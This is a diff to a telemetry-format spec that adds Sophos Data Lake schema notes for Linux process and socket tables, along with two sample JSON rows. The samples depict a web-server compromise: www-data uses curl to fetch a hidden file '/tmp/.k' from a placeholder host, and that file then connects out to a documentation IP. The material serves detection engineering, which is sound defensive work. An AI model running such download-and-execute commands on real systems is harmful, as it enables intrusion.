@@ -13,7 +13,9 @@ do. Its native outputs are:
 
 Platform rule: SOC-feed alerts/events use the **SIEM API item** (events and alerts as returned by the API, before the
 Sophos SIEM script rewrites keys). EDR detection detail uses the **Detections API item**. Process telemetry uses a
-**Data Lake result row**. Network/DNS/file telemetry has no confirmed native streamed form (see §4.7 and §6).
+**Data Lake result row** (Windows `running_processes_windows_sophos`, Linux `running_processes_linux_events`, §4.6b).
+On Linux a connection is the Data Lake `open_sockets` row (§4.6b). DNS / file telemetry and Windows connections have no
+confirmed native streamed form here (see §4.7 and §6).
 
 ---
 
@@ -417,6 +419,83 @@ fictitious but follow the documented pattern.)
 
 (Column set = the official guide's query. Value types of `*_rep_data` / `ml_score_data` and `uid`/`gid` on Windows
 are **UNVERIFIED**.)
+
+### 4.6b Data Lake rows from a Linux server (`running_processes_linux_events`, `open_sockets`)
+
+Column sets from the official Data Lake schema (Sophos schema viewer, Data Lake / Endpoint,
+https://docs.sophos.com/fusion/References/schemas/index.html?schema=xdr_schema_docs, downloadable as
+`schemas/xdr_schema_docs.json`, read 2026-12-12). `running_processes_linux_events` (platform linux, event driven):
+`sophos_pid`, `pids` ("will always be a single pid"), `name`, `cmdline`, `parent_name`, `parent_sophos_pid`, `path`,
+`gid`, `groupname`, `uid`, `username`, `euid`, `egid`, `sha1`, `sha256`, `time`, `category` (`process_activity`),
+`subcategory` (`process_create`), `timestamp_nano`. `open_sockets` (platforms windows, linux, darwin, every 30 s):
+`name`, `cmdline`, `pid`, `parent`, `path`, `remote_address`, `remote_port`, `local_address`. The Linux schema has no
+file-change table (`changed_files_windows_sophos` is Windows only), so a Linux file write has no Data Lake row.
+The integer after the colon in a Linux `sophos_pid` and the Linux `meta_os_*` values are **UNVERIFIED**.
+
+```json
+{
+  "calendar_time": "2026-09-29T08:20:11Z",
+  "endpoint_id": "4b1e7d22-9c3a-4f58-b0d6-2e7a91c4f803",
+  "host_identifier": "web-portal-01",
+  "ingestion_timestamp": "2026-09-29T08:20:14.207Z",
+  "message_identifier": "0f6c1e9a2b7d4c3e8a5f6b1d2c9e7a4f3b8d6c1e2a9f7b4d3c8e1a6f5b2d9c7e",
+  "query_name": "running_processes_linux_events",
+  "query_source": "xdr_only",
+  "schema_version": "1",
+  "upload_size": 1840,
+  "meta_hostname": "web-portal-01",
+  "meta_ip_address": "10.20.41.12",
+  "meta_os_name": "Ubuntu 22.04.4 LTS",
+  "meta_os_platform": "linux",
+  "meta_os_version": "22.04",
+  "meta_endpoint_type": "server",
+  "meta_eid": "4b1e7d22-9c3a-4f58-b0d6-2e7a91c4f803",
+  "sophos_pid": "31877:412093551870264415",
+  "pids": "31877",
+  "name": "curl",
+  "cmdline": "curl -s -o /tmp/.k https://files-cdn.example/k",
+  "parent_name": "dash",
+  "parent_sophos_pid": "31870:688214053370019284",
+  "path": "/usr/bin/curl",
+  "gid": 1104,
+  "groupname": "www-data",
+  "uid": 1104,
+  "username": "www-data",
+  "euid": 1104,
+  "egid": 1104,
+  "sha1": "6b1f3d2a9c8e7f4a5b0d1c2e3f4a5b6c7d8e9f0a",
+  "sha256": "3f2a9d8c7b6e5f4a3b2c1d0e9f8a7b6c5d4e3f2a1b0c9d8e7f6a5b4c3d2e1f0a",
+  "time": 1790670011,
+  "category": "process_activity",
+  "subcategory": "process_create",
+  "timestamp_nano": 1790670011204000000,
+  "customer_id": "a7d3c1e9-5b2f-4e60-8c14-9f2a6b3d0e75"
+}
+```
+
+```json
+{
+  "calendar_time": "2026-09-29T08:20:40Z",
+  "endpoint_id": "4b1e7d22-9c3a-4f58-b0d6-2e7a91c4f803",
+  "host_identifier": "web-portal-01",
+  "query_name": "open_sockets",
+  "query_source": "xdr_only",
+  "schema_version": "1",
+  "meta_hostname": "web-portal-01",
+  "meta_ip_address": "10.20.41.12",
+  "meta_os_platform": "linux",
+  "meta_eid": "4b1e7d22-9c3a-4f58-b0d6-2e7a91c4f803",
+  "name": ".k",
+  "cmdline": "/tmp/.k",
+  "pid": 31902,
+  "parent": 31870,
+  "path": "/tmp/.k",
+  "remote_address": "203.0.113.77",
+  "remote_port": 443,
+  "local_address": "10.20.41.12",
+  "customer_id": "a7d3c1e9-5b2f-4e60-8c14-9f2a6b3d0e75"
+}
+```
 
 ### 4.7 DNS / network / file-write telemetry — UNVERIFIED native form
 
